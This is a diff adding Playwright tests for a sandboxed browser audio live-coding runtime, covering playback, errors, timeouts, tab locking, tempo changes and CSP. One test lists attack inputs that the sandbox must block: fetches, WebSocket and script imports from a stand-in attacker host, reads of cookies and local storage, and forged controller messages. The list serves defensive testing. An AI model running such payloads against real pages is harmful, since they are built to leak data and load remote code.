@@ -1,0 +1,273 @@
+import { readFile } from 'node:fs/promises';
+import { test, expect, type Page } from '@playwright/test';
+import { rolldown } from 'rolldown';
+
+let demo = '';
+test.beforeAll(async () => {
+  const build = await rolldown({ input: 'tests/fixtures/audio/demo.ts', platform: 'browser' });
+  try { demo = (await build.generate({ format: 'iife', codeSplitting: false })).output[0].code!; }
+  finally { await build.close(); }
+});
+
+async function open(page: Page, hash = '') {
+  page.on('pageerror', (error) => { throw error; });
+  await page.route('**/audio/demo.html', (route) => route.fulfill({ contentType: 'text/html', body: '<!doctype html><title>Audio experiment</title><body><script src="/audio/demo.js"></script>' }));
+  await page.route('**/audio/demo.js', (route) => route.fulfill({ contentType: 'text/javascript', body: demo }));
+  await page.goto('/audio/demo.html' + hash);
+}
+async function prepare(page: Page, code?: string) {
+  if (code !== undefined) await page.getByRole('textbox', { name: 'Code' }).fill(code);
+  await page.getByRole('button', { name: 'Prepare', exact: true }).click();
+  await expect(page.locator('#result')).not.toHaveText('pending');
+}
+async function readEvidence(page: Page) {
+  return page.evaluate(() => (window as unknown as { audioTest: {
+    evidence: { peak: number; audioTime: number; evidence: { time: number; cycle: number; bpm: number; sound: string }[] };
+    applied: { targetCycle: number; targetTime: number }[];
+    queued: { targetCycle: number; targetTime: number }[];
+    missed: { targetCycle: number; targetTime: number }[];
+    meters: { peak: number; time: number }[];
+  } }).audioTest);
+}
+
+test('known sample and synth produce real nonzero output after gesture; Stop clears audio', async ({ page }) => {
+  await open(page);
+  await prepare(page);
+  await expect(page.locator('#result')).toHaveText('ok');
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('playing');
+  await expect.poll(async () => (await readEvidence(page)).evidence.peak).toBeGreaterThan(0.001);
+  const observed = await readEvidence(page);
+  console.log('G02 sample output', JSON.stringify(observed.evidence));
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+  await prepare(page, 'setcps(0.5); note("c3 e3 g3").s("sine").gain(0.25)');
+  await expect(page.locator('#result')).toHaveText('ok');
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect.poll(async () => (await readEvidence(page)).evidence.peak).toBeGreaterThan(0.001);
+  console.log('G02 synth output', JSON.stringify((await readEvidence(page)).evidence));
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+  for (let repeat = 0; repeat < 2; repeat++) {
+    await prepare(page, 'setcps(0.5); note("c3*4").s("sine").gain(0.25)');
+    await page.getByRole('button', { name: 'Play', exact: true }).click();
+    await expect.poll(async () => (await readEvidence(page)).evidence.peak).toBeGreaterThan(0.001);
+    await expect.poll(async () => (await readEvidence(page)).evidence.evidence.length).toBeGreaterThan(2);
+    await page.getByRole('button', { name: 'Stop', exact: true }).click();
+    await expect(page.locator('#status')).toHaveText('stopped');
+  }
+});
+
+test('invalid syntax, missing sample and sample HTTP error fail without replacing playing version', async ({ page }) => {
+  await open(page);
+  await prepare(page);
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('playing');
+  for (const code of ['s(', 's("missing_sample")']) {
+    await prepare(page, code);
+    await expect(page.locator('#result')).not.toHaveText('ok');
+    await expect(page.locator('#status')).toHaveText('playing');
+  }
+  await page.route('**/audio/elmali-kick-v1.wav', (route) => route.fulfill({ status: 404 }));
+  await prepare(page);
+  await expect(page.locator('#result')).toHaveText('MISSING_SAMPLE');
+  await expect(page.locator('#status')).toHaveText('playing');
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+});
+
+test('infinite evaluation and infinite query leave UI and Stop responsive; timeout recovery works', async ({ page }) => {
+  await open(page);
+  await prepare(page);
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('playing');
+  await page.getByRole('textbox', { name: 'Code' }).fill('while(true){}; s("sine")');
+  await page.getByRole('button', { name: 'Prepare', exact: true }).click();
+  const ticks = Number(await page.locator('#ticks').textContent());
+  await expect.poll(async () => Number(await page.locator('#ticks').textContent())).toBeGreaterThan(ticks + 3);
+  const start = Date.now();
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+  const stopLatency = Date.now() - start;
+  expect(stopLatency).toBeLessThan(1000);
+  await prepare(page, 's("sine").fmap(() => { while(true){} })');
+  await expect(page.locator('#result')).toHaveText('EVALUATION_TIMEOUT');
+  await prepare(page, 's("elmali_kick*4").gain(0.3)');
+  await expect(page.locator('#result')).toHaveText('ok');
+  console.log('G02 infinite loop Stop latency ms', stopLatency);
+});
+
+test('opaque Worker blocks network, app/storage access, imports and forged controller messages', async ({ page }) => {
+  const requests: string[] = [];
+  page.on('request', (request) => { if (/attack|api\/projects/.test(request.url())) requests.push(request.url()); });
+  await open(page);
+  const attacks = [
+    'await fetch("http://127.0.0.1:4312/api/projects"); s("sine")',
+    'await fetch("https://elmali-attack.invalid/attack"); s("sine")',
+    'new WebSocket("wss://elmali-attack.invalid/attack"); s("sine")',
+    'importScripts("https://elmali-attack.invalid/attack.js"); s("sine")',
+    'await import("https://elmali-attack.invalid/attack.js"); s("sine")',
+    'document.cookie; s("sine")',
+    'localStorage.getItem("fixture"); s("sine")',
+    'indexedDB.open("fixture"); s("sine")',
+    'new Worker(URL.createObjectURL(new Blob(["while(true){}"],{type:"text/javascript"}))); s("sine")',
+    'postMessage({type:"validationResult",runtimeEpoch:0}); s("sine")',
+    'postMessage({type:"applied",runtimeEpoch:0}); s("sine")',
+    'Object.getPrototypeOf(self).postMessage.call(self, {type:"validationResult",runtimeEpoch:0}); while(true){}; s("sine")',
+    'Object.getPrototypeOf(self).postMessage.call(self, {type:"applied",runtimeEpoch:0}); while(true){}; s("sine")',
+    's("sine").fast(1000)',
+  ];
+  for (const code of attacks) {
+    await prepare(page, code);
+    await expect(page.locator('#result')).not.toHaveText('ok');
+  }
+  expect(requests).toEqual([]);
+  await prepare(page, 's("elmali_kick*4").gain(0.3)');
+  await expect(page.locator('#result')).toHaveText('ok');
+  console.log('G02 attack cases', attacks.length, 'network requests', requests);
+});
+
+test('validation is hash/version/epoch-bound, audio-health not_run, and autoplay requires gesture', async ({ page }) => {
+  const decision = page.waitForEvent('console', { predicate: (message) => message.text().startsWith('Audio autoplay:'), timeout: 5000 });
+  await open(page, '#autoplay');
+  expect((await decision).text()).toBe('Audio autoplay: USER_GESTURE_REQUIRED');
+  await expect(page.locator('#result')).toHaveText('USER_GESTURE_REQUIRED');
+  const results = await page.evaluate(async () => {
+    const controller = (window as unknown as { audioTest: { controller: { play(): Promise<void>; prepare(value: unknown): Promise<unknown> } } }).audioTest.controller;
+    const errors: string[] = [];
+    for (const operation of [
+      () => controller.prepare({ code: 's("sine")', codeHash: '0'.repeat(64) }),
+      () => controller.prepare({ code: 's("sine")', engineVersion: 'wrong' }),
+      () => controller.prepare({ code: 's("sine")', sampleManifestVersion: 'wrong' }),
+    ]) { try { await operation(); } catch (cause) { errors.push((cause as Error).message); } }
+    return errors;
+  });
+  expect(results).toEqual(['STALE_VALIDATION', 'STALE_VALIDATION', 'STALE_VALIDATION']);
+  await prepare(page);
+  const validation = await page.evaluate(() => (window as unknown as { audioTest: { controller: { validation: { codeHash: string; runtimeEpoch: number; checks: { audioHealth: string } } } } }).audioTest.controller.validation);
+  expect(validation.codeHash).toMatch(/^[a-f0-9]{64}$/);
+  expect(validation.runtimeEpoch).toBe(0);
+  expect(validation.checks.audioHealth).toBe('not_run');
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  const after = await page.evaluate(() => (window as unknown as { audioTest: { controller: { validation: unknown; runtimeEpoch: number } } }).audioTest.controller);
+  expect(after.validation).toBeNull();
+  expect(after.runtimeEpoch).toBe(1);
+});
+
+test('first Play owns exclusive lock; losing tab needs a new explicit Play', async ({ page, context }) => {
+  await open(page);
+  const second = await context.newPage();
+  await open(second);
+  await prepare(page); await prepare(second);
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('playing');
+  await second.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(second.locator('#result')).toHaveText('AUDIO_OWNED_BY_ANOTHER_TAB');
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+  await expect(second.locator('#status')).toHaveText('stopped');
+  await second.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(second.locator('#status')).toHaveText('playing');
+  await second.getByRole('button', { name: 'Stop', exact: true }).click();
+});
+
+test('G03 single audio clock applies 120 to 128 at old bar boundary', async ({ page }) => {
+  await open(page);
+  await prepare(page, 'setcpm(30); s("elmali_kick*4").gain(0.3).delay(0.2).delaytime(0.15).delayfeedback(0.3)');
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('playing');
+  await expect.poll(async () => (await readEvidence(page)).evidence.evidence.length).toBeGreaterThan(2);
+  await prepare(page, 'setcpm(32); note("c3*4").s("sine").gain(0.25)');
+  await page.getByRole('button', { name: 'Apply', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('queued');
+  await expect.poll(async () => (await readEvidence(page)).applied.length).toBe(1);
+  await expect.poll(async () => (await readEvidence(page)).evidence.evidence.filter((event) => event.bpm === 128).length).toBeGreaterThan(3);
+  const observed = await readEvidence(page);
+  const transition = observed.applied[0];
+  const old = observed.evidence.evidence.filter((event) => event.bpm === 120);
+  const next = observed.evidence.evidence.filter((event) => event.bpm === 128);
+  expect(old.every((event) => event.time < transition.targetTime)).toBe(true);
+  expect(next.every((event) => event.time >= transition.targetTime)).toBe(true);
+  expect(next[0].time).toBeCloseTo(transition.targetTime, 3);
+  expect(next[1].time - next[0].time).toBeCloseTo(60 / 128, 3);
+  console.log('G03 clock transition', JSON.stringify({ transition, old, next }));
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+});
+
+test('queued snapshot survives a later preparation without Apply', async ({ page }) => {
+  await open(page);
+  await prepare(page);
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('playing');
+  await prepare(page, 'setcpm(32); note("c3*4").s("sine").gain(0.25)');
+  await page.getByRole('button', { name: 'Apply', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('queued');
+  await prepare(page, 'setcpm(36); note("c4*4").s("triangle").gain(0.25)');
+  await expect.poll(async () => (await readEvidence(page)).applied.length).toBe(1);
+  await expect.poll(async () => {
+    const data = await readEvidence(page);
+    return data.evidence.evidence.filter((event) => event.time >= data.applied[0].targetTime).length;
+  }).toBeGreaterThan(0);
+  const observed = await readEvidence(page);
+  expect(observed.evidence.evidence.find((event) => event.time >= observed.applied[0].targetTime)!.bpm).toBe(128);
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+});
+
+test('G03 missed boundary defers to the following old-tempo bar', async ({ page }) => {
+  await open(page);
+  await prepare(page);
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect.poll(async () => (await readEvidence(page)).evidence.audioTime).toBeGreaterThan(0);
+  await prepare(page, 'setcpm(32); note("c3*4").s("sine").gain(0.25)');
+  await page.getByRole('button', { name: 'Apply', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('queued');
+  const before = await readEvidence(page);
+  const target = before.queued[0];
+  const stall = Math.min(3000, (target.targetTime - before.evidence.audioTime) * 1000 + 250);
+  // Controlled trusted-scheduler stall tests a missed clock callback, never user/generated code in UI.
+  const audioFrame = page.frames().find((frame) => frame.url().endsWith('/audio/runtime.html'))!;
+  await audioFrame.evaluate((milliseconds) => {
+    const end = performance.now() + milliseconds;
+    while (performance.now() < end) { /* bounded scheduler delay */ }
+  }, stall);
+  await expect.poll(async () => (await readEvidence(page)).missed.length).toBeGreaterThan(0);
+  await expect.poll(async () => (await readEvidence(page)).applied.length).toBe(1);
+  const after = await readEvidence(page);
+  expect(after.applied[0].targetCycle).toBe(target.targetCycle + 1);
+  expect(after.applied[0].targetTime).toBeCloseTo(target.targetTime + 2, 3);
+  console.log('G03 missed boundary', JSON.stringify({ target, missed: after.missed, applied: after.applied }));
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+});
+
+test('G03 native delay tail remains after Apply to silence; Stop closes the output', async ({ page }) => {
+  await open(page);
+  await prepare(page, 'setcpm(30); s("elmali_kick*4").gain(0.3).delay(0.7).delaytime(0.3).delayfeedback(0.5)');
+  await page.getByRole('button', { name: 'Play', exact: true }).click();
+  await expect.poll(async () => (await readEvidence(page)).evidence.evidence.length).toBeGreaterThan(2);
+  await prepare(page, 'setcpm(32); silence');
+  await page.getByRole('button', { name: 'Apply', exact: true }).click();
+  await expect.poll(async () => (await readEvidence(page)).applied.length).toBe(1);
+  await expect.poll(async () => {
+    const observed = await readEvidence(page);
+    return observed.meters.filter((meter) => meter.time > observed.applied[0].targetTime + 0.3 && meter.peak > 0.0001).length;
+  }).toBeGreaterThan(0);
+  const observed = await readEvidence(page);
+  const boundary = observed.applied[0].targetTime;
+  expect(observed.evidence.evidence.filter((event) => event.time >= boundary)).toEqual([]);
+  console.log('G03 delay tail without new notes', JSON.stringify({ boundary, meters: observed.meters.filter((meter) => meter.time > boundary) }));
+  await page.getByRole('button', { name: 'Stop', exact: true }).click();
+  await expect(page.locator('#status')).toHaveText('stopped');
+  const count = (await readEvidence(page)).meters.length;
+  const ticks = Number(await page.locator('#ticks').textContent());
+  await expect.poll(async () => Number(await page.locator('#ticks').textContent())).toBeGreaterThan(ticks + 4);
+  expect((await readEvidence(page)).meters.length).toBe(count);
+});
+
+test('pinned runtime CSP and sample integrity manifest are present', async () => {
+  const html = await readFile('public/audio/runtime.html', 'utf8');
+  expect(html).toContain("connect-src 'none'");
+  expect(html).toContain("default-src 'none'");
+  const manifest = JSON.parse(await readFile('public/audio/manifest.json', 'utf8'));
+  expect(manifest.samples[0].license).toBe('CC0-1.0');
+});
